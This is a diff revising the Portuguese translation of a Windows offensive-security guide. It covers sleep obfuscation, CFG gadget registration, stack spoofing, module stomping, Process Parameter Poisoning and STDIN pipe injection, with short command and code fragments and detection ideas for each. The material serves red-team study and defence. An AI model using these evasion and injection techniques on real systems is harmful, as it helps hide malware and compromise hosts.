+Em vez de corrigir `Sleep`, use um hook nas **primitivas reais de espera/IPC** usadas pelo implante (`WaitForSingleObject(Ex)`, `WaitForMultipleObjects`, `ConnectNamedPipe`). Para esperas longas, envolva a chamada em uma cadeia de ofuscação no estilo Ekko que criptografa a imagem na memória durante a ociosidade:<sup>[[31]](#references)[[27]](#references)</sup>
 
-- Use `CreateTimerQueueTimer` para agendar uma sequência de callbacks que chamam `NtContinue` com frames `CONTEXT` preparados.
-- Cadeia típica (x64): definir a imagem como `PAGE_READWRITE` → criptografar com RC4 por meio de `advapi32!SystemFunction032` em toda a imagem mapeada → executar a espera bloqueante → descriptografar com RC4 → **restaurar as permissões por seção** percorrendo as seções PE → sinalizar a conclusão.
-- `RtlCaptureContext` fornece um `CONTEXT` modelo; clone-o em vários frames e defina os registradores (`Rip/Rcx/Rdx/R8/R9`) para invocar cada etapa.
+- Use `CreateTimerQueueTimer` para agendar uma sequência de callbacks que chamam `NtContinue` com quadros `CONTEXT` preparados.
+- Cadeia típica (x64): definir a imagem como `PAGE_READWRITE` → criptografar com RC4 via `advapi32!SystemFunction032` em toda a imagem mapeada → realizar a espera bloqueante → descriptografar com RC4 → **restaurar as permissões por seção** percorrendo as seções PE → sinalizar a conclusão.
+- `RtlCaptureContext` fornece um modelo `CONTEXT`; clone-o em vários quadros e defina os registradores (`Rip/Rcx/Rdx/R8/R9`) para invocar cada etapa.
 
-Detalhe operacional: retorne “success” para esperas longas (por exemplo, `WAIT_OBJECT_0`) para que o chamador continue enquanto a imagem está mascarada. Esse padrão oculta o módulo dos scanners durante períodos de ociosidade e evita a assinatura clássica de `Sleep()` com patch.
+Detalhe operacional: retorne “sucesso” para esperas longas (por exemplo, `WAIT_OBJECT_0`) para que o chamador continue enquanto a imagem está mascarada. Esse padrão oculta o módulo dos scanners durante períodos de ociosidade e evita a assinatura clássica de “`Sleep()` corrigido”.
 
 Ideias de detecção (baseadas em telemetria)
-- Rajadas de callbacks de `CreateTimerQueueTimer` que apontam para `NtContinue`.
-- Uso de `advapi32!SystemFunction032` em buffers contíguos grandes, do tamanho de uma imagem.
-- `VirtualProtect` aplicado a um intervalo grande, seguido pela restauração personalizada de permissões por seção.
+- Rajadas de callbacks de `CreateTimerQueueTimer` apontando para `NtContinue`.
+- `advapi32!SystemFunction032` usado em buffers contíguos grandes, do tamanho de uma imagem.
+- `VirtualProtect` aplicado a um intervalo amplo, seguido pela restauração personalizada de permissões por seção.
 
-### Registro de CFG em tempo de execução para gadgets de ofuscação de sleep
+### <span class="translation-source-anchor" id="runtime-cfg-registration-for-sleep-obfuscation-gadgets"></span>Registro de CFG em tempo de execução para gadgets de ofuscação de suspensão
 
-Em alvos com CFG habilitado, o primeiro salto indireto para um gadget no meio de uma função, como `jmp [rbx]` ou `jmp rdi`, geralmente causa uma falha no processo com `STATUS_STACK_BUFFER_OVERRUN`, pois o gadget não está presente nos metadados CFG do módulo. Para manter cadeias no estilo Ekko/Kraken em execução em processos protegidos:<sup>[[30]](#references)</sup>
+Em destinos com CFG habilitado, o primeiro salto indireto para um gadget no meio de uma função, como `jmp [rbx]` ou `jmp rdi`, geralmente causa a falha do processo com `STATUS_STACK_BUFFER_OVERRUN`, pois o gadget não está presente nos metadados de CFG do módulo. Para manter cadeias no estilo Ekko/Kraken em execução dentro de processos reforçados:<sup>[[30]](#references)</sup>
 
 - Registre todos os destinos indiretos usados pela cadeia com `NtSetInformationVirtualMemory(..., VmCfgCallTargetInformation, ...)` e entradas `CFG_CALL_TARGET_VALID`.
-- Para endereços dentro de imagens carregadas (`ntdll`, `kernel32`, `advapi32`), o `MEMORY_RANGE_ENTRY` deve começar na **base da imagem** e cobrir o **tamanho total da imagem**.
-- Para regiões mapeadas manualmente/PIC/stomped, use a **base da alocação** e o tamanho da alocação.
-- Marque não apenas o gadget de dispatch, mas também os exports alcançados indiretamente (`NtContinue`, `SystemFunction032`, `VirtualProtect`, `GetThreadContext`, `SetThreadContext`, syscalls de espera/evento) e quaisquer seções executáveis controladas pelo atacante que se tornarão alvos indiretos.
+- Para endereços dentro de imagens carregadas (`ntdll`, `kernel32`, `advapi32`), a `MEMORY_RANGE_ENTRY` deve começar na **base da imagem** e abranger o **tamanho total da imagem**.
+- Para regiões mapeadas manualmente/PIC/alteradas, use a **base da alocação** e o tamanho da alocação.
+- Marque não apenas o gadget de despacho, mas também as exportações alcançadas indiretamente (`NtContinue`, `SystemFunction032`, `VirtualProtect`, `GetThreadContext`, `SetThreadContext`, chamadas de sistema de espera/evento) e quaisquer seções executáveis controladas pelo invasor que se tornarão destinos indiretos.
 
-Isso transforma cadeias de sleep no estilo ROP/JOP, que “só funcionam em processos sem CFG”, em uma primitiva reutilizável para `explorer.exe`, navegadores, `svchost.exe` e outros endpoints compilados com `/guard:cf`.
+Isso transforma cadeias de suspensão no estilo ROP/JOP, que “só funcionam em processos sem CFG”, em uma primitiva reutilizável para `explorer.exe`, navegadores, `svchost.exe` e outros endpoints compilados com `/guard:cf`.
 
-### Spoofing de stack compatível com CET para threads em espera
+### <span class="translation-source-anchor" id="cet-safe-stack-spoofing-for-sleeping-threads"></span>Falsificação de pilha compatível com CET para threads suspensas
 
-A substituição completa de `CONTEXT` é ruidosa e pode falhar em sistemas CET Shadow Stack, pois um `Rip` falsificado ainda precisa corresponder à shadow stack de hardware. Um padrão mais seguro para mascaramento durante o sleep é:<sup>[[30]](#references)</sup>
+A substituição completa de `CONTEXT` é ruidosa e pode falhar em sistemas com Shadow Stack do CET, porque um `Rip` falsificado ainda precisa corresponder à pilha shadow de hardware. Um padrão mais seguro para mascarar a suspensão é:<sup>[[30]](#references)</sup>
 
-- Escolha outra thread no mesmo processo e leia os limites da stack `NT_TIB`/TEB (`StackBase`, `StackLimit`) por meio de `NtQueryInformationThread`.
+- Escolha outra thread no mesmo processo e leia os limites da pilha do `NT_TIB` / TEB (`StackBase`, `StackLimit`) por meio de `NtQueryInformationThread`.
 - Faça backup do TEB/TIB real da thread atual.
-- Capture o contexto real da thread em espera com `GetThreadContext`.
-- Copie **somente** o `Rip` real para o contexto falsificado, mantendo intactos o `Rsp`/estado da stack falsificados.
-- Durante o período de sleep, copie o `NT_TIB` da thread falsificada para o TEB atual, para que os stack walkers façam o unwind dentro de um intervalo de stack legítimo.
-- Após o fim da espera, restaure o TIB original e o contexto da thread.
+- Capture o contexto real de sono com `GetThreadContext`.
+- Copie **apenas** o `Rip` real para o contexto falsificado, mantendo intacto o estado da `Rsp`/pilha falsificado.
+- Durante a janela de sono, copie o `NT_TIB` da thread falsificada para o TEB atual, para que os percursos da pilha sejam desenrolados dentro de um intervalo legítimo de pilha.
+- Após a conclusão da espera, restaure o TIB e o contexto originais da thread.
 
-Isso mantém um ponteiro de instrução compatível com CET e, ao mesmo tempo, engana os stack walkers de EDR que confiam nos metadados da stack do TEB para validar os unwinds.
+Isso preserva um ponteiro de instrução consistente com CET enquanto engana os percursos de pilha do EDR que confiam nos metadados de pilha do TEB para validar os desenrolamentos.
 
-### Alternativa baseada em APC: Kraken Mask
+### <span class="translation-source-anchor" id="apc-based-alternative-kraken-mask"></span>Alternativa baseada em APC: Kraken Mask
 
-Se o dispatch por timer queue tiver uma assinatura muito conhecida, a mesma sequência de sleep-criptografia-spoofing-restauração pode ser executada a partir de uma thread auxiliar suspensa, usando APCs enfileiradas:<sup>[[27]](#references)</sup>
+Se o despacho por fila de temporizadores tiver uma assinatura muito característica, a mesma sequência de suspensão, criptografia, falsificação e restauração poderá ser executada a partir de uma thread auxiliar suspensa, usando APCs enfileiradas:<sup>[[27]](#references)</sup>
 
 - Crie uma thread auxiliar com `NtTestAlert` como ponto de entrada.
-- Enfileire frames `CONTEXT`/APCs preparados com `NtQueueApcThread` e processe-os com `NtAlertResumeThread`.
-- Armazene o estado da cadeia no heap, em vez de na stack auxiliar, para evitar esgotar a stack padrão de thread de 64 KB.
+- Enfileire quadros `CONTEXT`/APCs preparados com `NtQueueApcThread` e processe-os com `NtAlertResumeThread`.
+- Armazene o estado da cadeia no heap em vez de na pilha auxiliar para evitar esgotar a pilha padrão de 64 KB da thread.
 - Use `NtSignalAndWaitForSingleObject` para sinalizar atomicamente o evento de início e bloquear.
-- Suspenda a thread principal antes de restaurar o TIB/contexto (`NtSuspendThread` → restaurar → `NtResumeThread`) para reduzir a janela de corrida em que um scanner poderia capturar uma stack parcialmente restaurada.
+- Suspenda a thread principal antes de restaurar o TIB/contexto (`NtSuspendThread` → restaurar → `NtResumeThread`) para reduzir a janela de corrida durante a qual um scanner poderia detectar uma pilha parcialmente restaurada.
 
-Isso troca a assinatura `CreateTimerQueueTimer` + `NtContinue` por uma assinatura de thread auxiliar/APC, mantendo os mesmos objetivos de mascaramento RC4 e spoofing de stack.
+Isso substitui a assinatura `CreateTimerQueueTimer` + `NtContinue` por uma assinatura de thread auxiliar/APC, mantendo os mesmos objetivos de mascaramento RC4 e falsificação de pilha.
 
 Ideias adicionais de detecção
-- `NtSetInformationVirtualMemory` com `VmCfgCallTargetInformation` pouco antes de sleeps, esperas ou dispatch de APC.
-- `GetThreadContext`/`SetThreadContext` usados em torno de `WaitForSingleObject(Ex)`, `NtWaitForSingleObject`, `NtSignalAndWaitForSingleObject` ou `ConnectNamedPipe`.
-- `NtQueryInformationThread` seguido de gravações diretas nos limites da stack do TEB/TIB da thread atual.
-- Cadeias `NtQueueApcThread`/`NtAlertResumeThread` que chegam indiretamente a `SystemFunction032`, `VirtualProtect` ou helpers de restauração de permissões de seção.
-- Uso repetido de assinaturas curtas de gadgets, como `FF 23` (`jmp [rbx]`) ou `FF E7` (`jmp rdi`), como pivôs de dispatch dentro de módulos assinados.
+- `NtSetInformationVirtualMemory` com `VmCfgCallTargetInformation` pouco antes de suspensões, esperas ou despachos de APC.
+- `GetThreadContext`/`SetThreadContext` envolvidos em `WaitForSingleObject(Ex)`, `NtWaitForSingleObject`, `NtSignalAndWaitForSingleObject` ou `ConnectNamedPipe`.
+- `NtQueryInformationThread` seguido de gravações diretas nos limites de pilha do TEB/TIB da thread atual.
+- Cadeias `NtQueueApcThread`/`NtAlertResumeThread` que chegam indiretamente a `SystemFunction032`, `VirtualProtect` ou auxiliares de restauração de permissões de seção.
+- Uso repetido de assinaturas curtas de gadgets, como `FF 23` (`jmp [rbx]`) ou `FF E7` (`jmp rdi`), como pontos de desvio de despacho dentro de módulos assinados.
 
 
-## Precision Module Stomping
+## <span class="translation-source-anchor" id="precision-module-stomping"></span>Esmagamento preciso de módulos
 
-Module stomping executa payloads a partir da **seção `.text` de uma DLL já mapeada dentro do processo-alvo**, em vez de alocar memória executável privada óbvia ou carregar uma DLL sacrificial nova. O alvo da sobrescrita deve ser uma **imagem carregada e respaldada em disco**, cujo espaço de código possa comportar o payload sem corromper caminhos de código dos quais o processo ainda precisa.<sup>[[1]](#references)[[2]](#references)</sup>
+O esmagamento de módulos executa cargas úteis na **seção `.text` de uma DLL já mapeada dentro do processo de destino** , em vez de alocar memória executável privada evidente ou carregar uma nova DLL sacrificial. O alvo da sobrescrita deve ser uma **imagem carregada e respaldada em disco** , cujo espaço de código possa acomodar a carga útil sem corromper caminhos de código de que o processo ainda precisa.<sup>[[1]](#references)[[2]](#references)</sup>
 
-### Seleção confiável de alvos
+### <span class="translation-source-anchor" id="reliable-target-selection"></span>Seleção confiável do alvo
 
-O stomping ingênuo contra módulos comuns, como `uxtheme.dll` ou `comctl32.dll`, é frágil: a DLL pode não estar carregada no processo remoto, e uma região de código pequena demais pode causar uma falha no processo. Um fluxo de trabalho mais confiável é:
+O esmagamento ingênuo de módulos comuns, como `uxtheme.dll` ou `comctl32.dll`, é frágil: a DLL pode não estar carregada no processo remoto, e uma região de código pequena demais fará o processo falhar. Um fluxo de trabalho mais confiável é:
 
-1. Enumere os módulos do processo-alvo e mantenha uma lista de inclusão **somente com nomes** de DLLs já carregadas.
-2. Primeiro, compile o payload e registre seu **tamanho exato em bytes**.
-3. Analise DLLs candidatas no disco e compare o **`Misc_VirtualSize` da seção `.text`** do PE com o tamanho do payload. Isso é mais importante que o tamanho do arquivo, pois reflete o tamanho da seção executável **quando mapeada em memória**.
-4. Analise a **Export Address Table (EAT)** e escolha o RVA de uma função exportada como deslocamento inicial do stomping.
-5. Calcule o **raio de impacto**: se o payload ultrapassar o limite da função selecionada, sobrescreverá exports adjacentes posicionados depois dela na memória.
+1. Enumere os módulos do processo de destino e mantenha uma **lista de inclusão contendo apenas nomes** das DLLs já carregadas.
+2. Crie primeiro o payload e registre seu **tamanho exato em bytes**.
+3. Examine as DLLs candidatas no disco e compare **`.text` `Misc_VirtualSize`** da seção PE com o tamanho do payload. Isso importa mais do que o tamanho do arquivo porque reflete o tamanho da seção executável **quando mapeada na memória**.
+4. Analise a **Export Address Table (EAT)** e escolha o RVA de uma função exportada como deslocamento inicial do stomp.
+5. Calcule o **raio de impacto**: se o payload exceder os limites da função selecionada, ele sobrescreverá as exportações adjacentes dispostas depois dela na memória.
 
-Helpers de recon/seleção comuns vistos em uso:
+Helpers típicos de reconhecimento/seleção encontrados na prática:
 
 ```cmd
 list-process-dlls.exe -p <PID> -n -o c:\payloads\modules.txt
@@ -1373,46 +1373,46 @@ python dump-exports.py -f <dll_path>
 python blast-radius.py -f <dll_path> -fnc <export_name> -s <payload_size>
 ```
 
-Notas operacionais
+Observações operacionais
 - Prefira DLLs **já carregadas** no processo remoto para evitar a telemetria de `LoadLibrary`/carregamentos inesperados de imagens.
-- Prefira exports raramente executados pelo aplicativo-alvo; caso contrário, caminhos normais de código podem atingir os bytes stomped antes ou depois da criação do thread.
-- Implants grandes muitas vezes exigem alterar a incorporação do shellcode de um literal de string para um **array de bytes/inicializador entre chaves**, para que o buffer completo seja representado corretamente no código-fonte do injector.
+- Prefira exportações raramente executadas pelo aplicativo de destino; caso contrário, os caminhos normais de código podem acessar os bytes sobrescritos antes ou depois da criação da thread.
+- Implantes grandes geralmente exigem mudar a incorporação do shellcode de um literal de string para um **inicializador de matriz de bytes/com chaves** , para que o buffer inteiro seja representado corretamente no código-fonte do injetor.
 
 Ideias de detecção
-- Gravações remotas em páginas executáveis respaldadas por imagem (`MEM_IMAGE`, `PAGE_EXECUTE*`), em vez das alocações privadas RWX/RX mais comuns.
-- Pontos de entrada de exports cujos bytes na memória já não correspondem ao arquivo de origem em disco.
-- Threads remotos ou pivôs de contexto que começam a execução dentro de um export legítimo de DLL cujos primeiros bytes foram modificados recentemente.
-- Sequências suspeitas de `VirtualProtect(Ex)` / `WriteProcessMemory` em páginas `.text` de DLL, seguidas da criação de thread.
+- Gravações remotas em **páginas executáveis respaldadas por imagem** (`MEM_IMAGE`, `PAGE_EXECUTE*`), em vez das alocações privadas RWX/RX mais comuns.
+- Pontos de entrada de exportações cujos bytes na memória já não correspondem aos do arquivo de origem no disco.
+- Threads remotas ou desvios de contexto que iniciam a execução dentro de uma exportação de DLL legítima cujos primeiros bytes foram modificados recentemente.
+- Sequências suspeitas de `VirtualProtect(Ex)` / `WriteProcessMemory` em páginas `.text` de DLLs, seguidas pela criação de uma thread.
 
-## Process Parameter Poisoning (P3)
+## <span class="translation-source-anchor" id="process-parameter-poisoning-p3"></span>Envenenamento de parâmetros do processo (P3)
 
-Process Parameter Poisoning (P3) é uma técnica de **injeção de processos / evasão de EDR** que evita o caminho clássico de gravação remota (`VirtualAllocEx` + `WriteProcessMemory`). Em vez de copiar bytes para um processo-alvo já em execução, ela explora o fato de que o Windows **copia parâmetros de inicialização selecionados de `CreateProcessW` para o processo filho** e os armazena em `PEB->ProcessParameters` (`RTL_USER_PROCESS_PARAMETERS`).<sup>[[28]](#references)[[29]](#references)</sup>
+O envenenamento de parâmetros do processo (P3) é uma técnica de **injeção de processo / evasão de EDR** que evita o caminho clássico de gravação remota (`VirtualAllocEx` + `WriteProcessMemory`). Em vez de copiar bytes para um destino já em execução, ela explora o fato de que o Windows **copia parâmetros de inicialização selecionados de `CreateProcessW` para o processo filho** e os armazena em `PEB->ProcessParameters` (`RTL_USER_PROCESS_PARAMETERS`).<sup>[[28]](#references)[[29]](#references)</sup>
 
-### Vetores envenenáveis copiados por `CreateProcessW`
+### <span class="translation-source-anchor" id="poisonable-carriers-copied-by-createprocessw"></span>Dados portadores suscetíveis a envenenamento, copiados por `CreateProcessW`
 
-Vetores úteis:
+Os dados portadores úteis são:
 
 - `lpCommandLine` → `RTL_USER_PROCESS_PARAMETERS.CommandLine`
 - `lpEnvironment` (com `CREATE_UNICODE_ENVIRONMENT`) → `RTL_USER_PROCESS_PARAMETERS.Environment`
 - `STARTUPINFO.lpReserved` → `RTL_USER_PROCESS_PARAMETERS.ShellInfo`
 
-Restrições práticas dos vetores:
+Restrições práticas dos dados portadores:
 
-- `lpCommandLine` deve apontar para **memória gravável** para `CreateProcessW` e tem um limite de **32.767 caracteres Unicode**, incluindo o terminador nulo.
-- `lpEnvironment` deve ser um bloco de ambiente Unicode composto por strings sucessivas `NAME=VALUE\0`, terminadas por um `\0` adicional.
-- `lpReserved` é oficialmente reservado, então o mapeamento para `ShellInfo` deve ser tratado como um detalhe de implementação, não como um contrato documentado estável.
+- `lpCommandLine` deve apontar para uma **memória gravável** para `CreateProcessW` e tem o limite de **32.767 caracteres Unicode** , incluindo o terminador nulo.
+- `lpEnvironment` deve ser um bloco de ambiente Unicode composto por strings `NAME=VALUE\0` consecutivas e terminado por um `\0` adicional.
+- `lpReserved` está oficialmente reservado, portanto o mapeamento `ShellInfo` deve ser tratado como um detalhe de implementação, e não como um contrato documentado estável.
 
-Isso transforma a criação normal de processos na **primitiva de transferência do payload**. O operador cria o processo filho com dados de inicialização controlados pelo atacante e deixa o Windows realizar a cópia entre processos.
+Isso transforma a criação normal de processos na **primitiva de transferência de payload**. O operador cria o processo filho com dados de inicialização controlados pelo atacante e deixa o Windows realizar a cópia entre processos.
 
-### Fluxo de busca remota sem APIs de gravação remota
+### <span class="translation-source-anchor" id="remote-lookup-flow-without-remote-write-apis"></span>Fluxo de consulta remota sem APIs de gravação remota
 
-Após a criação do processo filho, localize o buffer copiado usando primitivas **somente de leitura**:
+Após a criação do processo filho, localize o buffer copiado usando primitivas de **somente leitura** :
 
-1. `NtQueryInformationProcess(ProcessBasicInformation)` → obtém `PROCESS_BASIC_INFORMATION.PebBaseAddress`
-2. Leia o `PEB` remoto
-3. Siga `PEB.ProcessParameters`
-4. Leia `RTL_USER_PROCESS_PARAMETERS`
-5. Use o ponteiro selecionado:
+1. `NtQueryInformationProcess(ProcessBasicInformation)` → obter `PROCESS_BASIC_INFORMATION.PebBaseAddress`
+2. Ler o `PEB` remoto
+3. Seguir `PEB.ProcessParameters`
+4. Ler `RTL_USER_PROCESS_PARAMETERS`
+5. Usar o ponteiro selecionado:
    - `parameters.CommandLine.Buffer`
    - `parameters.Environment`
    - `parameters.ShellInfo.Buffer`
@@ -1426,27 +1426,27 @@ NtReadVirtualMemoryEx(hProcess, peb.ProcessParameters, &params, sizeof(params), 
 // params.CommandLine.Buffer / params.Environment / params.ShellInfo.Buffer
 ```
 
-### Executando o buffer de parâmetros copiado
+### <span class="translation-source-anchor" id="executing-the-copied-parameter-buffer"></span>Executar o buffer de parâmetros copiado
 
-A região de parâmetros copiada geralmente é `RW`, não executável. Uma cadeia P3 comum é:
+A região de parâmetros copiada normalmente é `RW`, e não executável. Uma cadeia P3 comum é:
 
 1. Criar o processo normalmente (não suspenso)
-2. Tornar a página de parâmetros escolhida executável com `NtProtectVirtualMemory` / `VirtualProtectEx`
-3. Reutilizar o handle da thread principal já retornado em `PROCESS_INFORMATION`
+2. Tornar executável a página de parâmetros escolhida com `NtProtectVirtualMemory` / `VirtualProtectEx`
+3. Reutilizar o identificador do thread principal já retornado em `PROCESS_INFORMATION`
 4. Redirecionar a execução com `NtSetContextThread` (`CONTEXT_CONTROL`, sobrescrever `RIP`)
 
-Ao contrário dos workflows clássicos de thread hijacking, isso **não requer** `SuspendThread` / `ResumeThread`; o contexto pode ser alterado diretamente no handle da thread principal retornado.
+Ao contrário dos fluxos clássicos de sequestro de thread, isso **não exige** `SuspendThread` / `ResumeThread`; o contexto pode ser alterado diretamente no identificador do thread principal retornado.
 
 Isso evita várias APIs comumente monitoradas para injeção:
 
 - `VirtualAllocEx` / `NtAllocateVirtualMemory(Ex)`
 - `WriteProcessMemory` / `NtWriteVirtualMemory`
 - `CreateRemoteThread` / `NtCreateThreadEx`
-- muitas vezes também `SuspendThread` / `ResumeThread`
+- frequentemente também `SuspendThread` / `ResumeThread`
 
-### Limitação de byte nulo e shellcode em etapas
+### <span class="translation-source-anchor" id="null-byte-limitation-and-staged-shellcode"></span>Limitação de bytes nulos e shellcode em estágios
 
-Os três carriers são **dados de string ou semelhantes a strings**, então um payload bruto que contenha `0x00` é truncado durante a transferência. Uma solução prática é usar um **primeiro estágio sem bytes nulos** que reconstrói constantes em tempo de execução e, em seguida, carrega um segundo estágio arbitrário.
+Os três meios de transporte são **dados de string ou semelhantes a strings**, portanto, um payload bruto que contenha `0x00` é truncado durante a transferência. Uma solução prática é usar um **primeiro estágio sem bytes nulos** que reconstrói constantes em tempo de execução e, em seguida, carrega um segundo estágio arbitrário.
 
 Um padrão simples é a síntese de constantes baseada em XOR:
 
@@ -1456,82 +1456,82 @@ mov r15, XOR_B
 xor rax, r15 ; result = desired value, without embedding 0x00 bytes
 ```
 
-Isso permite que o primeiro estágio crie strings na stack, argumentos de API, caminhos de DLL ou um loader de shellcode de segundo estágio sem incorporar bytes nulos no parâmetro transportado.
+Isso permite que o primeiro estágio crie strings na pilha, argumentos de API, caminhos de DLL ou um carregador de shellcode de segundo estágio sem incorporar bytes nulos no parâmetro transportado.
 
-### Chamadas de API baseadas na stack no primeiro estágio
+### <span class="translation-source-anchor" id="stack-based-api-calls-from-the-first-stage"></span>Chamadas de API baseadas na pilha a partir do primeiro estágio
 
 Quando o primeiro estágio precisa chamar APIs como `LoadLibraryA`, ele pode:
 
-- colocar a string/buffer na stack do processo de destino
-- reservar o **shadow space de 32 bytes do x64**
-- definir `RCX`, `RDX`, `R8`, `R9` com constantes ou ponteiros relativos a `RSP`
+- colocar a string/o buffer na pilha do processo de destino
+- reservar o **espaço shadow de 32 bytes do x64**
+- definir `RCX`, `RDX`, `R8`, `R9` como constantes ou ponteiros relativos a `RSP`
 - manter `RSP` **alinhado a 16 bytes** antes da chamada
 
-Um segundo estágio pode então ser copiado da stack para uma alocação `PAGE_READWRITE`, ter suas permissões alteradas para `PAGE_EXECUTE_READ` com `VirtualProtect` e receber um salto, evitando uma alocação RWX direta.
+Em seguida, um segundo estágio pode ser copiado da pilha para uma alocação `PAGE_READWRITE`, alterada para `PAGE_EXECUTE_READ` com `VirtualProtect` e executada por meio de um salto, evitando uma alocação RWX direta.
 
-### Ideias para detecção
+### <span class="translation-source-anchor" id="detection-ideas"></span>Ideias de detecção
 
-Boas oportunidades de hunting mencionadas pelos autores:
+Boas oportunidades de detecção mencionadas pelos autores:
 
-- `VirtualProtectEx` / `NtProtectVirtualMemory` tornando **executáveis páginas de parâmetros do processo**
+- `VirtualProtectEx` / `NtProtectVirtualMemory` tornando **executáveis as páginas dos parâmetros do processo**
 - essa alteração de proteção seguida por `SetThreadContext` / `NtSetContextThread`
-- leituras remotas do `PEB` e, em seguida, de `RTL_USER_PROCESS_PARAMETERS`
+- leituras remotas de `PEB` e, em seguida, de `RTL_USER_PROCESS_PARAMETERS`
 - valores de `lpCommandLine`, `lpEnvironment` ou `STARTUPINFO.lpReserved` excepcionalmente longos ou com alta entropia durante a criação do processo
 
-### Observações
+### <span class="translation-source-anchor" id="notes"></span>Observações
 
-- P3 é um **truque de transferência entre processos**, não uma primitiva de execução completa por si só: o parâmetro copiado ainda precisa ter suas permissões alteradas para execução e de um método de redirecionamento da execução.
-- `RtlCreateProcessReflection` / Dirty Vanity foi considerado pelos autores, mas rejeitado porque internamente usa primitivas suspeitas, como `NtWriteVirtualMemory` e `NtCreateThreadEx`.
+- P3 é um **truque de transferência entre processos**, não uma primitiva de execução completa por si só: o parâmetro copiado ainda exige uma alteração das permissões para execução e um método de redirecionamento da execução.
+- `RtlCreateProcessReflection` / Dirty Vanity foi considerado pelos autores, mas rejeitado porque internamente chega a primitivas suspeitas, como `NtWriteVirtualMemory` e `NtCreateThreadEx`.
 
-Para entrega de payload em um processo Windows **existente** por meio de descrições de thread, seguida pelo hijacking do endereço de retorno de uma thread em espera, veja [Thread Name-Calling and Waiting Thread Hijacking](windows-process-injection-thread-name-calling-waiting-thread-hijacking.md).
+Para a entrega de payload a um processo do Windows **existente** por meio de descrições de thread, seguida pelo sequestro do endereço de retorno de uma thread em espera, consulte [Chamadas por nome de thread e sequestro de threads em espera](windows-process-injection-thread-name-calling-waiting-thread-hijacking.md).
 
-## Console STDIN pipe injection
+## <span class="translation-source-anchor" id="console-stdin-pipe-injection"></span>Injeção por pipe de STDIN do console
 
-Um processo filho de console interativo também pode ser usado como **primitiva de transferência de payload**. O injector redireciona a entrada padrão do processo filho para um pipe e envia um marker seguido de shellcode. Depois que o programa de console lê os dados para sua própria memória privada, o injector localiza esse buffer, torna-o executável e redireciona uma thread filha para ele. Isso evita `VirtualAllocEx` e `WriteProcessMemory`, mas ainda é process injection, não um bypass geral de EDR.<sup>[[41]](#references)</sup>
+Um processo filho de console interativo também pode ser usado como **primitiva de transferência de payload**. O injetor redireciona a entrada padrão do filho para um pipe e envia um marcador seguido de shellcode. Depois que o programa de console lê os dados para sua própria memória privada, o injetor localiza esse buffer, torna-o executável e redireciona para ele uma thread do processo filho. Isso evita `VirtualAllocEx` e `WriteProcessMemory`, mas ainda é injeção de processo, não uma forma geral de contornar o EDR.<sup>[[41]](#references)</sup>
 
-Apesar da descrição de "named-pipe", a implementação de referência chama `CreatePipe`, que cria um **anonymous pipe**. O Windows implementa anonymous pipes com objetos de pipe nomeados exclusivos internamente, mas o PoC não seleciona um caminho `\\.\pipe\<name>` nem chama `CreateNamedPipe`. Ele cria handles herdáveis com um descritor de segurança padrão, coloca o handle de leitura em `STARTUPINFO.hStdInput`, define `STARTF_USESTDHANDLES` e inicia um novo processo filho com a herança de handles habilitada. Portanto, esse PoC inicia o executável de console fornecido; ele não conecta o pipe a um processo existente.<sup>[[41]](#references)[[42]](#references)[[43]](#references)</sup>
+Apesar da descrição de "pipe nomeado", a implementação de referência chama `CreatePipe`, que cria um **pipe anônimo**. O Windows implementa pipes anônimos com objetos de pipe nomeados exclusivamente de forma interna, mas a PoC não escolhe um caminho `\\.\pipe\<name>` nem chama `CreateNamedPipe`. Ela cria identificadores herdáveis com um descritor de segurança padrão, coloca o identificador de leitura em `STARTUPINFO.hStdInput`, define `STARTF_USESTDHANDLES` e inicia um novo processo filho com a herança de identificadores habilitada. Portanto, esta PoC inicia o executável de console fornecido; ela não conecta seu pipe a um processo existente.<sup>[[41]](#references)[[42]](#references)[[43]](#references)</sup>
 
-### Fluxo de trabalho de referência
+### <span class="translation-source-anchor" id="reference-workflow"></span>Fluxo de trabalho de referência
 
 A implementação usa a seguinte sequência:<sup>[[41]](#references)</sup>
 
-1. Cria pares de anonymous pipes para `STDIN` e `STDOUT` do processo filho. Desabilita a herança nos dois handles do lado do processo pai e fecha no processo pai as cópias dos handles do lado do processo filho após a criação do processo.
-2. Inicia um executável interativo, como `netsh.exe` ou `nslookup.exe`, com `CREATE_NEW_CONSOLE`. O processo filho herda os handles padrão redirecionados.
-3. Envia o array binário completo `rawData` com `WriteFile` pelo handle de `STDIN` do lado do processo pai. O programa de console consome os bytes e deixa uma cópia em uma de suas regiões privadas confirmadas.
-4. Percorre o espaço de endereçamento do processo filho com `VirtualQueryEx`, lê regiões candidatas `MEM_PRIVATE` com `ReadProcessMemory` e procura o marker no início de `rawData`.
-5. Altera o buffer encontrado para `PAGE_EXECUTE_READWRITE` com `VirtualProtectEx`.
-6. Identifica a thread principal, suspende-a, define `RIP` como `found_address + 0x19` com `NtSetContextThread` e retoma a thread.
+1. Crie pares de pipes anônimos para o `STDIN` e o `STDOUT` do processo filho. Desative a herança nos dois handles do lado do processo pai e feche as cópias dos handles do lado do processo filho no pai após a criação do processo.
+2. Inicie um executável interativo, como `netsh.exe` ou `nslookup.exe`, com `CREATE_NEW_CONSOLE`. O processo filho herda os handles padrão redirecionados.
+3. Envie o array binário completo `rawData` com `WriteFile` pelo handle `STDIN` do lado do processo pai. O programa de console consome os bytes e mantém uma cópia em uma de suas regiões privadas confirmadas.
+4. Percorra o espaço de endereçamento do processo filho com `VirtualQueryEx`, leia regiões candidatas `MEM_PRIVATE` com `ReadProcessMemory` e procure o marcador no início de `rawData`.
+5. Altere o buffer encontrado para `PAGE_EXECUTE_READWRITE` com `VirtualProtectEx`.
+6. Identifique a thread principal, suspenda-a, defina `RIP` como `found_address + 0x19` com `NtSetContextThread` e retome a thread.
 
 ```powershell
 InjectSetConsole.exe C:\Windows\System32\netsh.exe
 ```
 
-A implementação fornecida é específica para x64: ela modifica `CONTEXT.Rip`, e o payload incorporado é shellcode x64. `rawData` começa com um marcador de 25 bytes, então os bytes executáveis começam no offset hexadecimal `0x19`. Ao substituir o payload, preserve esse layout ou atualize juntos o marcador, o vetor de busca, o tamanho do array e o offset de execução. Os comentários do código também listam `0x0A`, `0x0D` e `0x1A` como caracteres proibidos. Esse fluxo de trabalho não altera o token nem os privilégios do processo filho.<sup>[[41]](#references)</sup>
